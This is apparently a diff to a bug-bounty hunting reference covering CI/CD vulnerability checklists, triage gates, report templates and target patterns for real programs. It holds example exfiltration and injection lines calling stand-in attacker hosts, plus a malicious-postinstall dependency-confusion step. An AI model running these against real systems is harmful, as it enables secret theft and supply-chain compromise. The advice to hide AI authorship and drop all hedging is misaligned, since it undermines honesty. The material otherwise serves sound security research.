 github.event.pull_request.title / .body / .head.ref
@@ -1315,6 +1422,7 @@ github.head_ref
 - [ ] **Request forgery (SSRF)** — attacker-controlled URL in `curl`/`wget` within workflow
 
 ### Category 2: Pipeline Poisoning & Untrusted Checkout
+
 - [ ] **Untrusted checkout** — `actions/checkout` on `pull_request_target` without explicit safe ref
 - [ ] **TOCTOU** — label-gated approval + mutable ref
 - [ ] **Reusable workflow taint** — `secrets: inherit` passes all secrets to called workflow
@@ -1323,24 +1431,28 @@ github.head_ref
 - [ ] **ArtiPACKED** — `persist-credentials: true` (default) leaks `.git/config` credentials in uploaded artifacts
 
 ### Category 3: Supply Chain & Dependency Security (CICD-SEC-08)
+
 - [ ] **Unpinned actions** — `uses: actions/checkout@v4` (mutable tag) instead of SHA pin
 - [ ] **Impostor commit** — fork network allows pushing commits that appear to belong to upstream
 - [ ] **Ref confusion** — ambiguous tag/branch names exploited
 - [ ] **Known vulnerable actions** — check against GHSA database
 
 ### Category 4: Credential & Secret Protection
+
 - [ ] **Secret exfiltration** — `curl https://evil.com/${{ secrets.TOKEN }}` in workflow
 - [ ] **Secrets in artifacts** — uploaded artifacts contain `.env`, credentials
 - [ ] **Unmasked secrets** — `fromJson()` derived values bypass GitHub's automatic masking
 - [ ] **Hardcoded credentials** — API keys, passwords directly in workflow YAML
 
 ### Category 5: Triggers & Access Control (CICD-SEC-01)
+
 - [ ] **Dangerous triggers without mitigation** — `pull_request_target` or `workflow_run` with no `permissions: {}`
 - [ ] **Label-based approval bypass** — `if: contains(github.event.pull_request.labels.*.name, 'approved')` is spoofable
 - [ ] **Excessive GITHUB_TOKEN permissions** — `permissions: write-all` when only `contents: read` needed
 - [ ] **Self-hosted runners in public repos** — untrusted PRs execute on org infrastructure
 
 ### Category 6: AI Agent Security (2025+)
+
 - [ ] **Unrestricted AI trigger** — `allowed_non_write_users: "*"`
 - [ ] **Excessive tool grants** — AI agent given Bash/Write/Edit tools in untrusted trigger context
 - [ ] **Prompt injection via workflow context** — event data interpolated into AI agent prompt
@@ -1358,7 +1470,7 @@ gh issue create --repo TARGET/REPO --title '"; curl https://ATTACKER.burpcollabo
 ### Real-World GHSAs (Proven Payouts)
 
 | GHSA | Action | Bug Class | Severity |
-|---|---|---|---|
+| --- | --- | --- | --- |
 | GHSA-gq52-6phf-x2r6 | tj-actions/branch-names | Expression injection via branch name | Critical |
 | GHSA-4xqx-pqpj-9fqw | atlassian/gajira-create | Code injection in privileged trigger | Critical |
 | GHSA-g86g-chm8-7r2p | check-spelling/check-spelling | Secret exposure in build logs | Critical |
@@ -1371,6 +1483,7 @@ gh issue create --repo TARGET/REPO --title '"; curl https://ATTACKER.burpcollabo
 | GHSA-hw6r-g8gj-2987 | pytorch/pytorch | Argument injection in build workflow | Moderate |
 
 ### CI/CD A→B Chains
+
 ```
 Expression injection → secret exfiltration → cloud account takeover
 Untrusted checkout → Makefile RCE → deploy key theft → repo takeover
@@ -1419,7 +1532,8 @@ npm publish  # with malicious postinstall script
 }
 ```
 
-### Also Check:
+### Also Check
+
 - **Ruby gems:** `gem search TARGET --remote` — check for unpublished internal gem names
 - **Python packages:** `pip search TARGET` or check requirements.txt
 - **Go modules:** Check go.mod for private module paths
@@ -1435,29 +1549,37 @@ npm publish  # with malicious postinstall script
 All 7 must be YES. Any NO → STOP. See also `references/supervisor.md` for detailed triage flow.
 
 ### Q1: Can I exploit this RIGHT NOW with a real PoC?
+
 Write the exact HTTP request. If you cannot produce a working request → KILL IT.
 
 ### Q2: Does it affect a REAL user who took NO unusual actions?
+
 No "the user would need to..." with 5 preconditions. Victim did nothing special.
 
 ### Q3: Is the impact concrete (money, PII, ATO, RCE)?
+
 "Technically possible" is not impact. "I read victim's SSN" is impact.
 
 ### Q4: Is this in scope per the program policy?
+
 Check the exact domain/endpoint against the program's scope page.
 
 ### Q5: Did I check Hacktivity/changelog for duplicates?
+
 Search the program's disclosed reports and recent changelog entries.
 
 ### Q6: Is this NOT on the "always rejected" list?
+
 Check the list below. If it's there and you can't chain it → KILL IT.
 
 ### Q7: Would a triager reading this say "yes, that's a real bug"?
+
 Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 ## 4 Pre-Submission Gates (from supervisor.md)
 
 ### Gate 0: Reality Check (30 seconds)
+
 ```
 [ ] The bug is real — confirmed with actual HTTP requests, not just code reading
 [ ] The bug is in scope — checked program scope explicitly
@@ -1466,6 +1588,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ```
 
 ### Gate 1: Impact Validation (2 minutes)
+
 ```
 [ ] I can answer: "What can an attacker DO that they couldn't before?"
 [ ] The answer is more than "see non-sensitive data"
@@ -1474,6 +1597,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ```
 
 ### Gate 2: Deduplication Check (5 minutes)
+
 ```
 [ ] Searched HackerOne Hacktivity for this program + similar bug title
 [ ] Searched GitHub issues for target repo
@@ -1482,6 +1606,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ```
 
 ### Gate 3: Report Quality (10 minutes)
+
 ```
 [ ] Title: One sentence, contains vuln class + location + impact
 [ ] Steps to reproduce: Copy-pasteable HTTP request
@@ -1493,7 +1618,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 ## CVSS 3.1 Quick Guide
 
 | Score | Severity | Typical Bug |
-|-------|----------|-------------|
+| ------- | ---------- | ------------- |
 | 0-3.9 | Low | Info disclosure (non-sensitive) |
 | 4-6.9 | Medium | IDOR (read PII), Stored XSS (low impact) |
 | 7-8.9 | High | IDOR (write/delete), SQLi, Race (double spend) |
@@ -1547,6 +1672,7 @@ An attacker with <access level> can:
 ```
 
 ### Format Rules (non-negotiable)
+
 - **Zero fluff.** Every sentence must carry technical weight.
 - **No hedging.** Never write "may", "could potentially", "it is possible that". If the code allows it, state it as fact.
 - **Present tense throughout.**
@@ -1558,26 +1684,30 @@ An attacker with <access level> can:
 ### Platform Adaptations
 
 | Platform | Additional requirement |
-|----------|----------------------|
+| ---------- | ---------------------- |
 | `h1` | Append CVSS 3.1 vector string as code block if `--cvss` |
 | `immunefi` | Add **Asset Type**, **Blockchain/Tech Stack**, **Vulnerability Category** |
 | `bugcrowd` | Use Bugcrowd severity labels (P1/P2/P3/P4) alongside plain label |
 | `intigriti` | Add **Impact** tag field to metadata strip |
 
 ## Report Title Formula
+
 ```
 [Bug Class] in [Exact Endpoint/Feature] allows [attacker role] to [impact] [victim scope]
 ```
+
 **Good:** `IDOR in /api/v2/invoices/{id} allows authenticated user to read any customer's invoice data`
 **Bad:** `IDOR vulnerability found`
 
 ## Impact Statement Formula
+
 ```
 An [attacker with X access level] can [exact action] by [method], resulting in [business harm].
 This requires [prerequisites] and leaves [detection/reversibility].
 ```
 
 ## Human Tone Rules (Avoid AI-Sounding Writing)
+
 - Start sentences with the impact, not the vulnerability name
 - Write like you're explaining to a smart developer, not a textbook
 - Use "I" and active voice: "I found that..." not "A vulnerability was discovered..."
@@ -1585,6 +1715,7 @@ This requires [prerequisites] and leaves [detection/reversibility].
 - No em dashes, no "comprehensive/leverage/seamless/ensure"
 
 ## The 60-Second Pre-Submit Checklist
+
 ```
 [ ] Title follows formula: [Class] in [endpoint] allows [actor] to [impact]
 [ ] First sentence states exact impact in plain English
@@ -1599,8 +1730,9 @@ This requires [prerequisites] and leaves [detection/reversibility].
 ```
 
 ## Severity Escalation Language
+
 | Program Says | You Counter With |
-|---|---|
+| --- | --- |
 | "Requires authentication" | "Attacker needs only a free account (no special role)" |
 | "Limited impact" | "Affects [N] users / [PII type] / [$ amount]" |
 | "Already known" | "Show me the report number — I searched and found none" |
@@ -1612,6 +1744,7 @@ This requires [prerequisites] and leaves [detection/reversibility].
 ## Confidence Scoring
 
 Start at **100**, deduct:
+
 - Partial attack path: **-20**
 - Bounded, non-compounding impact: **-15**
 - Requires specific (but achievable) state: **-10**
@@ -1637,6 +1770,7 @@ Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target se
 ### Tier 1: Highest ROI Targets
 
 **GitLab (12 reports, $134K total bounty)**
+
 - Biggest attack surface of any program — code hosting, CI/CD, wiki, imports
 - Top bug classes: RCE (4), File Read/Write (3), SSRF, Data Leak, SSTI
 - Key attack surfaces:
@@ -1648,6 +1782,7 @@ Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target se
 - Hunting strategy: Focus on import/export features, check for path traversal in any file copy/move operation
 
 **Shopify (8 reports, $50K total bounty)**
+
 - Top bug classes: Privilege Escalation (4), SSRF, OAuth, Credential Leak, SSTI
 - Key attack surfaces:
   - **Email confirmation flow** — bypass leads to full store takeover via SSO
@@ -1657,6 +1792,7 @@ Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target se
 - Hunting strategy: Download all Shopify apps, extract .env from asar files, check OAuth flows
 
 **PayPal (6 reports, $93.9K total bounty — highest $/report)**
+
 - Top bug classes: XSS (2), RCE, Token Leak, DoS, IDOR
 - Key attack surfaces:
   - **Login page** — cache poisoning → stored XSS on paypal.com/signin
@@ -1666,6 +1802,7 @@ Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target se
 - Hunting strategy: Focus on auth flows, cache poisoning, supply chain
 
 **Snapchat (7 reports, $65K total bounty)**
+
 - Top bug classes: Infrastructure Misconfig (3), RCE, Auth Bypass, SSRF
 - Key attack surfaces:
   - **Internal tools** — Jenkins, Grafana, CI dashboards exposed
@@ -1677,16 +1814,19 @@ Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target se
 ### Tier 2: Consistent Payouts
 
 **Valve (5 reports, $40K)**
+
 - Game client RCE (buffer overflow, XSS in chat), SQLi, payment tampering
 - Attack surface: Steam client, game servers, report generation API
 - Key: Client-side parsing of untrusted data (server info, chat messages)
 
 **X / xAI (4 reports, $20.16K)**
+
 - Pre-auth RCE via VPN (Pulse Secure 1-day), auth bypass, CRLF injection
 - Attack surface: VPN infrastructure, Digits API, web properties
 - Key: Monitor VPN vendor patches, test immediately after disclosure
 
 **Uber (3 reports, $40.4K)**
+
 - Info disclosure (bonjour.uber.com RPC), OAuth chain, leaked certificates
 - Attack surface: Internal microservices, mobile APIs, OAuth flows
 - Key: Check old/mobile API versions, leaked certs in git history
@@ -1702,7 +1842,7 @@ Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target se
 ### Cross-Target Patterns
 
 | Attack Vector | Programs Hit | Avg Bounty |
-|---------------|-------------|------------|
+| --------------- | ------------- | ------------ |
 | Leaked tokens in code/apps | Shopify, Starbucks, Snapchat, Superhuman | $10-50K |
 | HTTP smuggling → session hijack | Slack, LY Corp, Zomato, New Relic | $0-6.5K |
 | Infrastructure misconfig (Jenkins/K8s) | Snapchat | $10-25K |
@@ -1716,7 +1856,7 @@ Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target se
 ## Conditionally Valid With Chain
 
 | Low Finding | + Chain | = Valid Bug |
-|------------|---------|-------------|
+| ------------ | --------- | ------------- |
 | Open redirect | + OAuth code theft | ATO |
 | Clickjacking | + sensitive action + PoC | Account action |
 | CORS wildcard | + credentialed exfil | Data theft |
